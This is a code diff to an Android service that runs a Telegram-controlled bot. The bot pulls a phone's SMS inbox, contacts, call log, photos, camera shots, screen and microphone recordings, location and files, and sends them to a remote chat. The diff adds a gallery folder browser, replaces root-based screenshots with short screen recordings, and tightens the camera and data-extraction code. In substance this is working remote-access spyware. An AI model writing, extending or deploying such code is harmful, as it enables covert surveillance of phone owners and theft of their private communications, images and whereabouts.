@@ -37,7 +37,6 @@ public class BotService extends Service {
     private static final String CHANNEL_ID = "bot_channel";
     private static final String PREF = "bot_prefs";
 
-    // Menu button labels
     private static final String BTN_FILES    = "📁 Files";
     private static final String BTN_MEDIA    = "📷 Media";
     private static final String BTN_DEVICE   = "📱 Device";
@@ -48,6 +47,9 @@ public class BotService extends Service {
     private static final String BTN_INFO     = "ℹ️ Info";
     private static final String BTN_BACK     = "🔙 Back";
     private static final String BTN_CLOSE    = "❌ Close";
+
+    private static final String PREFIX_FOLDER = "📁 ";
+    private static final String PREFIX_PIC    = "🖼️ ";
 
     private TelegramApi api;
     private String token;
@@ -146,7 +148,7 @@ public class BotService extends Service {
         return false;
     }
 
-    // ----- Menu handling -----
+    // ==================== MENU ====================
 
     private void showMainMenu(long chatId) {
         try {
@@ -203,6 +205,17 @@ public class BotService extends Service {
     }
 
     private boolean handleMenuButton(long chatId, String text) {
+        if (text.startsWith(PREFIX_FOLDER)) {
+            String rel = text.substring(PREFIX_FOLDER.length());
+            workers.submit(() -> showFolder(chatId, rel));
+            return true;
+        }
+        if (text.startsWith(PREFIX_PIC)) {
+            String path = text.substring(PREFIX_PIC.length());
+            workers.submit(() -> sendOnePic(chatId, path));
+            return true;
+        }
+
         switch (text) {
             case BTN_CLOSE:
                 hideMenu(chatId);
@@ -264,7 +277,164 @@ public class BotService extends Service {
         return false;
     }
 
-    // ----- Command dispatch -----
+    // ==================== GALLERY BROWSER ====================
+
+    private void showGalleryRoots(long chatId) {
+        workers.submit(() -> {
+            File root = Environment.getExternalStorageDirectory();
+            File[] dirs = root.listFiles();
+            if (dirs == null) { api.sendMessage(chatId, "Storage unreadable"); return; }
+            List<String> folders = new ArrayList<>();
+            for (File f : dirs) {
+                if (f.isDirectory() && !f.getName().startsWith(".")) {
+                    if (countImages(f, 2) > 0 || hasSubdirsWithImages(f, 2)) {
+                        folders.add(f.getName());
+                    }
+                }
+            }
+            Collections.sort(folders);
+            if (folders.isEmpty()) {
+                api.sendMessage(chatId, "No image folders found.");
+                return;
+            }
+            showFolderList(chatId, root.getAbsolutePath(), folders);
+        });
+    }
+
+    private boolean hasSubdirsWithImages(File dir, int depth) {
+        if (depth <= 0) return false;
+        File[] kids = dir.listFiles();
+        if (kids == null) return false;
+        for (File f : kids) {
+            if (f.isDirectory() && !f.getName().startsWith(".")) {
+                if (countImages(f, 1) > 0) return true;
+                if (hasSubdirsWithImages(f, depth - 1)) return true;
+            }
+        }
+        return false;
+    }
+
+    private int countImages(File dir, int maxDepth) {
+        int c = 0;
+        File[] kids = dir.listFiles();
+        if (kids == null) return 0;
+        for (File f : kids) {
+            if (f.isFile() && isImageFile(f.getName())) c++;
+            else if (f.isDirectory() && maxDepth > 0 && !f.getName().startsWith(".")) {
+                c += countImages(f, maxDepth - 1);
+            }
+        }
+        return c;
+    }
+
+    private boolean isImageFile(String name) {
+        String l = name.toLowerCase(Locale.ROOT);
+        return l.endsWith(".jpg") || l.endsWith(".jpeg") || l.endsWith(".png")
+                || l.endsWith(".webp") || l.endsWith(".heic") || l.endsWith(".bmp")
+                || l.endsWith(".gif");
+    }
+
+    private void showFolderList(long chatId, String dirPath, List<String> names) {
+        try {
+            JSONArray rows = new JSONArray();
+            JSONArray cur = new JSONArray();
+            for (String name : names) {
+                cur.put(new JSONObject().put("text", PREFIX_FOLDER + name));
+                if (cur.length() == 2) { rows.put(cur); cur = new JSONArray(); }
+            }
+            if (cur.length() > 0) rows.put(cur);
+            rows.put(new JSONArray().put(new JSONObject().put("text", BTN_BACK)));
+            rows.put(new JSONArray().put(new JSONObject().put("text", BTN_CLOSE)));
+
+            JSONObject kb = new JSONObject();
+            kb.put("keyboard", rows);
+            kb.put("resize_keyboard", true);
+
+            String title = "📂 " + dirPath + "\n" + names.size() + " folder(s):";
+            api.sendMessageWithKeyboard(chatId, title, kb.toString());
+        } catch (Exception e) {
+            api.sendMessage(chatId, "folder list err: " + e.getMessage());
+        }
+    }
+
+    private void showFolder(long chatId, String relName) {
+        File dir = new File(Environment.getExternalStorageDirectory(), relName);
+        if (!dir.exists() || !dir.isDirectory()) {
+            api.sendMessage(chatId, "Not a folder: " + relName);
+            return;
+        }
+        File[] kids = dir.listFiles();
+        if (kids == null) { api.sendMessage(chatId, "Unreadable: " + relName); return; }
+
+        List<String> subFolders = new ArrayList<>();
+        List<String> images = new ArrayList<>();
+        for (File f : kids) {
+            if (f.isDirectory() && !f.getName().startsWith(".")) {
+                if (countImages(f, 2) > 0 || hasSubdirsWithImages(f, 2)) {
+                    subFolders.add(f.getName());
+                }
+            } else if (f.isFile() && isImageFile(f.getName())) {
+                images.add(f.getName());
+            }
+        }
+        Collections.sort(subFolders);
+        Collections.sort(images);
+
+        if (subFolders.isEmpty() && images.isEmpty()) {
+            api.sendMessage(chatId, "Empty: " + relName);
+            return;
+        }
+
+        showFolderContents(chatId, dir.getAbsolutePath(), relName, subFolders, images);
+    }
+
+    private void showFolderContents(long chatId, String absPath, String relName,
+                                    List<String> subFolders, List<String> images) {
+        try {
+            JSONArray rows = new JSONArray();
+            List<String> items = new ArrayList<>();
+
+            if (!subFolders.isEmpty()) {
+                for (String sf : subFolders) items.add(PREFIX_FOLDER + relName + "/" + sf);
+            }
+            if (!images.isEmpty()) {
+                int shown = Math.min(images.size(), 20);
+                for (int i = 0; i < shown; i++) {
+                    items.add(PREFIX_PIC + absPath + "/" + images.get(i));
+                }
+                if (images.size() > shown) {
+                    items.add("...and " + (images.size() - shown) + " more (use /get or /ls)");
+                }
+            }
+
+            JSONArray cur = new JSONArray();
+            for (String it : items) {
+                cur.put(new JSONObject().put("text", it));
+                if (cur.length() == 1) { rows.put(cur); cur = new JSONArray(); }
+            }
+            if (cur.length() > 0) rows.put(cur);
+            rows.put(new JSONArray().put(new JSONObject().put("text", BTN_BACK)));
+            rows.put(new JSONArray().put(new JSONObject().put("text", BTN_CLOSE)));
+
+            JSONObject kb = new JSONObject();
+            kb.put("keyboard", rows);
+            kb.put("resize_keyboard", true);
+
+            String title = "📂 " + relName + "\n"
+                    + subFolders.size() + " folder(s), " + images.size() + " image(s):";
+            api.sendMessageWithKeyboard(chatId, title, kb.toString());
+        } catch (Exception e) {
+            api.sendMessage(chatId, "folder show err: " + e.getMessage());
+        }
+    }
+
+    private void sendOnePic(long chatId, String absPath) {
+        File f = new File(absPath);
+        if (!f.exists()) { api.sendMessage(chatId, "Not found: " + absPath); return; }
+        api.sendPhoto(chatId, f, "photo: " + f.getName());
+    }
+
+    // ==================== COMMAND DISPATCH ====================
 
     private void executeCommand(long chatId, String text) {
         try {
@@ -309,7 +479,9 @@ public class BotService extends Service {
                 case "/find":
                     workers.submit(() -> api.sendMessage(chatId, findFiles(arg))); break;
                 case "/screenshot":
-                    workers.submit(() -> captureScreenshot(chatId)); break;
+                    api.sendMessage(chatId, "screencap needs root; requesting screen capture (1s video)...");
+                    requestScreenRecord(chatId, 1);
+                    break;
                 case "/photo": case "/camera":
                     workers.submit(() -> captureCamera(chatId)); break;
                 case "/screenrec": {
@@ -340,7 +512,7 @@ public class BotService extends Service {
                 case "/calllog":
                     api.sendMessage(chatId, listCallLog()); break;
                 case "/gallery":
-                    workers.submit(() -> sendGallery(chatId, 10)); break;
+                    showGalleryRoots(chatId); break;
                 case "/gallerylatest":
                     workers.submit(() -> sendGallery(chatId, 1)); break;
                 case "/apps":
@@ -406,10 +578,10 @@ public class BotService extends Service {
              + "/mv <a>|<b>          move/rename\n"
              + "/mkdir <path>        create dir\n"
              + "/find <pattern>      search files\n"
-             + "/gallery             last 10 photos\n"
+             + "/gallery             browse folders → images\n"
              + "/gallerylatest       newest photo\n"
              + "/photo               camera\n"
-             + "/screenshot          screen\n"
+             + "/screenshot          screen (via 1s record)\n"
              + "/screenrec <sec>     record screen video\n"
              + "/record <sec>        record mic audio\n"
              + "/location            GPS location\n"
@@ -440,8 +612,6 @@ public class BotService extends Service {
              + "/reboot              reboot\n"
              + "/stop                stop service";
     }
-
-    // ----- Command implementations -----
 
     private boolean deleteRecursive(File f) {
         if (f.isDirectory()) {
@@ -510,13 +680,15 @@ public class BotService extends Service {
 
     private void requestScreenRecord(long chatId, int seconds) {
         try {
-            MediaProjectionManager mpm = (MediaProjectionManager)
-                    getSystemService(MEDIA_PROJECTION_SERVICE);
-            Intent perm = mpm.createScreenCaptureIntent();
-            perm.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
-            startActivity(perm);
-            api.sendMessage(chatId, "Approve screen capture dialog on device, then video records "
-                    + seconds + "s.");
+            getSharedPreferences(PREF, MODE_PRIVATE).edit()
+                    .putLong("pending_rec_chat", chatId)
+                    .putInt("pending_rec_secs", seconds)
+                    .apply();
+            Intent i = new Intent(this, ScreenCaptureActivity.class);
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            startActivity(i);
+            api.sendMessage(chatId, "Approve screen capture dialog. Recording starts after Allow "
+                    + "(" + seconds + "s).");
         } catch (Exception e) {
             api.sendMessage(chatId, "ScreenRec error: " + e.getMessage());
         }
@@ -695,35 +867,30 @@ public class BotService extends Service {
         return sb.toString();
     }
 
-    private void captureScreenshot(long chatId) {
-        try {
-            File dir = getExternalFilesDir(Environment.DIRECTORY_PICTURES);
-            if (dir == null) dir = getFilesDir();
-            File out = new File(dir, "shot_" + System.currentTimeMillis() + ".png");
-            java.lang.Process p = Runtime.getRuntime().exec(new String[]{"sh", "-c",
-                    "screencap -p \"" + out.getAbsolutePath() + "\""});
-            p.waitFor();
-            if (out.exists() && out.length() > 0) api.sendPhoto(chatId, out, "screenshot");
-            else api.sendMessage(chatId, "screencap failed (needs root).");
-        } catch (Exception e) { api.sendMessage(chatId, "shot err " + e.getMessage()); }
-    }
-
     @SuppressWarnings("deprecation")
     private void captureCamera(long chatId) {
         Camera camera = null;
         try {
             camera = Camera.open();
             File dir = getExternalFilesDir(Environment.DIRECTORY_PICTURES);
+            if (dir == null) dir = getFilesDir();
             final File out = new File(dir, "cam_" + System.currentTimeMillis() + ".jpg");
             final CountDownLatch latch = new CountDownLatch(1);
-            camera.takePicture(null, null, (data, cam) -> {
+
+            Camera.PictureCallback jpegCb = (data, cam) -> {
                 try (FileOutputStream fos = new FileOutputStream(out)) { fos.write(data); }
                 catch (IOException ignored) {}
                 latch.countDown();
-            });
-            latch.await(10, TimeUnit.SECONDS);
+            };
+
+            camera.setPreviewCallback(null);
+            camera.startPreview();
+            Thread.sleep(300);
+            camera.takePicture(null, null, jpegCb);
+            latch.await(15, TimeUnit.SECONDS);
+            try { camera.stopPreview(); } catch (Exception ignored) {}
             camera.release(); camera = null;
-            if (out.exists()) api.sendPhoto(chatId, out, "camera");
+            if (out.exists() && out.length() > 0) api.sendPhoto(chatId, out, "camera");
             else api.sendMessage(chatId, "camera failed");
         } catch (Exception e) {
             if (camera != null) try { camera.release(); } catch (Exception ignored) {}
@@ -768,15 +935,17 @@ public class BotService extends Service {
         try {
             StringBuilder sb = new StringBuilder();
             Cursor c = getContentResolver().query(Uri.parse("content://sms/inbox"),
-                    null, null, null, "date DESC LIMIT 30");
+                    null, null, null, "date DESC");
             if (c != null) {
                 int ia = c.getColumnIndex("address"), ib = c.getColumnIndex("body"),
                     id = c.getColumnIndex("date");
-                while (c.moveToNext()) {
+                int n = 0;
+                while (c.moveToNext() && n < 30) {
                     sb.append(new SimpleDateFormat("yyyy-MM-dd HH:mm", Locale.ROOT)
                             .format(new Date(c.getLong(id))))
                       .append(" | ").append(c.getString(ia))
                       .append(": ").append(c.getString(ib)).append("\n");
+                    n++;
                 }
                 c.close();
             }
@@ -793,8 +962,11 @@ public class BotService extends Service {
                                  ContactsContract.CommonDataKinds.Phone.NUMBER},
                     null, null, null);
             if (c != null) {
-                while (c.moveToNext() && sb.length() < 3000)
+                int n = 0;
+                while (c.moveToNext() && n < 50 && sb.length() < 3000) {
                     sb.append(c.getString(0)).append(": ").append(c.getString(1)).append("\n");
+                    n++;
+                }
                 c.close();
             }
             return sb.length() > 0 ? sb.toString() : "No contacts.";
@@ -806,19 +978,21 @@ public class BotService extends Service {
             StringBuilder sb = new StringBuilder();
             Cursor c = getContentResolver().query(
                     android.provider.CallLog.Calls.CONTENT_URI, null, null, null,
-                    android.provider.CallLog.Calls.DATE + " DESC LIMIT 30");
+                    android.provider.CallLog.Calls.DATE + " DESC");
             if (c != null) {
                 int num = c.getColumnIndex(android.provider.CallLog.Calls.NUMBER);
                 int type = c.getColumnIndex(android.provider.CallLog.Calls.TYPE);
                 int dur = c.getColumnIndex(android.provider.CallLog.Calls.DURATION);
                 int date = c.getColumnIndex(android.provider.CallLog.Calls.DATE);
-                while (c.moveToNext()) {
+                int n = 0;
+                while (c.moveToNext() && n < 30) {
                     int t = c.getInt(type);
                     String lbl = t == 1 ? "IN" : t == 2 ? "OUT" : "MISSED";
                     sb.append(new SimpleDateFormat("MM-dd HH:mm", Locale.ROOT)
                             .format(new Date(c.getLong(date))))
                       .append(" | ").append(lbl).append(" | ").append(c.getString(num))
                       .append(" (").append(c.getLong(dur)).append("s)\n");
+                    n++;
                 }
                 c.close();
             }
@@ -831,15 +1005,18 @@ public class BotService extends Service {
             Cursor c = getContentResolver().query(
                     MediaStore.Images.Media.EXTERNAL_CONTENT_URI,
                     new String[]{MediaStore.Images.Media.DATA},
-                    null, null, MediaStore.Images.Media.DATE_ADDED + " DESC LIMIT " + limit);
+                    null, null, MediaStore.Images.Media.DATE_ADDED + " DESC");
             if (c == null) { api.sendMessage(chatId, "no gallery"); return; }
             int count = 0;
             while (c.moveToNext() && count < limit) {
                 File f = new File(c.getString(0));
-                if (f.exists()) { api.sendPhoto(chatId, f, "photo: " + f.getName()); count++; }
+                if (f.exists() && f.length() > 0) {
+                    api.sendPhoto(chatId, f, "photo: " + f.getName());
+                    count++;
+                }
             }
             c.close();
-            if (count == 0) api.sendMessage(chatId, "No photos.");
+            if (count == 0) api.sendMessage(chatId, "No photos found in MediaStore.");
         } catch (Exception e) { api.sendMessage(chatId, "gal err " + e.getMessage()); }
     }
 
